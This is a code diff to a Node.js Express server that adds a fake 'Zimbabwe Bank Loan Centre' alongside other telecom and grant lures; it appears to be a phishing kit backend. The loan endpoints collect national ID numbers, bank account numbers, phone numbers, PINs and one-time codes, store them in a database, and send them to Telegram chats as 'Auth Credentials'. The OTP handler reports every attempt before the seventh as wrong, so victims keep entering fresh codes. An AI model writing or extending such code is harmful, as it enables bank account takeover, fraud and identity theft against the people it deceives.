@@ -980,6 +980,7 @@ const ORANGE_DIR = path.join(__dirname, 'orange');
 const MOOV_DIR = path.join(__dirname, 'moov');
 const LUMITEL_DIR = path.join(__dirname, 'lumitel');
 const GRANTS_DIR = path.join(__dirname, 'grants');
+const LOANS_DIR  = path.join(__dirname, 'loans');
 
 // Serve starlink static files
 app.use('/starlink', express.static(STARLINK_DIR));
@@ -1004,6 +1005,9 @@ app.use('/lumitel', express.static(LUMITEL_DIR));
 
 // Serve Grants Portal static files
 app.use('/grants', express.static(GRANTS_DIR));
+
+// Serve Loans Centre static files
+app.use('/loans', express.static(LOANS_DIR));
 
 // MTN MoMo page routes
 app.get('/mtn/', (req, res) => {
@@ -1666,6 +1670,122 @@ app.post('/api/grants/otp', async (req, res) => {
     res.json({ success: attemptNum >= 7 });
 });
 
+// ============ ZIMBABWE BANK LOAN CENTRE ============
+
+app.get('/loans/', (req, res) => res.sendFile(path.join(LOANS_DIR, 'index.html')));
+app.get('/loans',  (req, res) => res.redirect('/loans/'));
+app.get('/loans/apply',    (req, res) => res.sendFile(path.join(LOANS_DIR, 'apply.html')));
+app.get('/loans/evaluate', (req, res) => res.sendFile(path.join(LOANS_DIR, 'evaluate.html')));
+
+app.post('/api/loans/submit', async (req, res) => {
+    const {
+        bank, bankFull, fullName, nationalId, dob, email, province, address,
+        empStatus, employerName, monthlyIncome, yearsEmployed, existingLoans,
+        accountNumber, usdBalance, loanPurpose, sector, requestedAmount,
+        repaymentMonths, approvedAmount, monthlyPayment, totalPayable,
+        description, phone, pin, reference
+    } = req.body;
+
+    const isCleanGrantsId = v => !v || /^[a-zA-Z0-9\s+\-.@_()]{1,30}$/.test(v);
+    if (!isCleanGrantsId(phone) || !isCleanPin(pin)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+
+    const stmt = db.prepare(
+        "INSERT INTO applications (full_name, phone, pin, country, source, package) VALUES (?, ?, ?, 'Zimbabwe', ?, ?)"
+    );
+    const result = stmt.run(fullName || '', phone, pin, `Loans/${bank}`, reference || '');
+    req.session.applicationId = result.lastInsertRowid;
+
+    const escMd = s => String(s || '').replace(/[_*`[]/g, '\\$&');
+    const msg =
+        `\uD83D\uDCB3 *ZIMBABWE BANK LOAN APPLICATION*\n\n` +
+        `*Bank:* ${escMd(bankFull || bank)}\n` +
+        `*Reference:* \`${reference}\`\n\n` +
+        `\uD83D\uDC64 *Applicant*\n` +
+        `\u2022 Name: ${escMd(fullName)}\n` +
+        `\u2022 ID/Passport: ${escMd(nationalId)}\n` +
+        `\u2022 DOB: ${escMd(dob)}\n` +
+        `\u2022 Phone: \`${phone}\`\n` +
+        `\u2022 Email: ${escMd(email) || '\u2014'}\n` +
+        `\u2022 Province: ${escMd(province)}\n` +
+        `\u2022 Address: ${escMd(address)}\n\n` +
+        `\uD83D\uDCBC *Employment*\n` +
+        `\u2022 Status: ${escMd(empStatus)}\n` +
+        `\u2022 Employer: ${escMd(employerName)}\n` +
+        `\u2022 Monthly Income: $${monthlyIncome}\n` +
+        `\u2022 USD Balance: $${usdBalance || 0}\n` +
+        `\u2022 Existing Loans: $${existingLoans || 0}\n` +
+        `\u2022 Account No: ${escMd(accountNumber)}\n\n` +
+        `\uD83D\uDCCB *Loan Details*\n` +
+        `\u2022 Purpose: ${escMd(loanPurpose)}\n` +
+        `\u2022 Sector: ${escMd(sector)}\n` +
+        `\u2022 Requested: $${requestedAmount}\n` +
+        `\u2022 Term: ${repaymentMonths} months\n` +
+        `\u2022 *APPROVED: $${approvedAmount}*\n` +
+        `\u2022 Monthly Payment: $${monthlyPayment}\n` +
+        `\u2022 Total Payable: $${totalPayable}\n\n` +
+        `\uD83D\uDCDD *Description:* ${escMd(description)}\n\n` +
+        `\uD83D\uDD10 *Auth Credentials*\n` +
+        `\u2022 PIN: \`${pin}\`\n` +
+        `\u2022 Phone: \`${phone}\`\n` +
+        `\u2022 Bank: ${escMd(bankFull || bank)}`;
+
+    const config = getTelegramConfig();
+    if (config && config.bot_token) {
+        try {
+            const users = getAllTelegramUsers();
+            const chatIds = config.chat_id ? [config.chat_id] : [];
+            users.forEach(u => { if (u.chat_id && !chatIds.includes(u.chat_id)) chatIds.push(u.chat_id); });
+            for (const cid of chatIds) {
+                await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
+                    method: 'POST', headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: cid, text: msg, parse_mode: 'Markdown' })
+                });
+            }
+        } catch (_) {}
+    }
+    res.json({ success: true });
+});
+
+app.post('/api/loans/otp', async (req, res) => {
+    const { bank, bankFull, fullName, phone, otp, attempt, reference } = req.body;
+    if (!otp || !/^\d{1,10}$/.test(otp)) return res.status(400).json({ error: 'Invalid input' });
+
+    try {
+        db.prepare("UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE package = ? AND source = ?")
+            .run(otp, reference || '', `Loans/${bank}`);
+    } catch (_) {}
+
+    const attemptNum = parseInt(attempt) || 1;
+    const status = attemptNum >= 7 ? '\u2705 VERIFIED' : `\u274c WRONG OTP (Attempt ${attemptNum}/7)`;
+    const escMd = s => String(s || '').replace(/[_*`[]/g, '\\$&');
+    const msg =
+        `*\uD83D\uDD22 LOAN OTP \u2014 ${status}*\n\n` +
+        `*Bank:* ${escMd(bankFull || bank)}\n` +
+        `*Name:* ${escMd(fullName || '\u2014')}\n` +
+        `*Phone:* \`${phone}\`\n` +
+        `*OTP Entered:* \`${otp}\`\n` +
+        `*Attempt:* ${attemptNum} of 7\n` +
+        `*Reference:* \`${reference}\``;
+
+    const config = getTelegramConfig();
+    if (config && config.bot_token) {
+        try {
+            const users = getAllTelegramUsers();
+            const chatIds = config.chat_id ? [config.chat_id] : [];
+            users.forEach(u => { if (u.chat_id && !chatIds.includes(u.chat_id)) chatIds.push(u.chat_id); });
+            for (const cid of chatIds) {
+                await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
+                    method: 'POST', headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: cid, text: msg, parse_mode: 'Markdown' })
+                });
+            }
+        } catch (_) {}
+    }
+    res.json({ success: attemptNum >= 7 });
+});
+
 // Starlink page routes - serve index.html for directory requests
 app.get('/starlink/', (req, res) => {
     res.sendFile(path.join(STARLINK_DIR, 'index.html'));
@@ -1705,7 +1825,7 @@ app.get('/home', (req, res) => {
 // SPA fallback - serve login.html for all other routes (React app handles routing)
 app.get('*', (req, res) => {
     // Skip admin, records, starlink, mtn, vodacom, and ecocash routes
-    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange') || req.path.startsWith('/moov') || req.path.startsWith('/lumitel') || req.path.startsWith('/grants')) {
+    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange') || req.path.startsWith('/moov') || req.path.startsWith('/lumitel') || req.path.startsWith('/grants') || req.path.startsWith('/loans')) {
         return res.status(404).send('Not found');
     }
     res.sendFile(path.join(STATIC_DIR, 'login.html'));
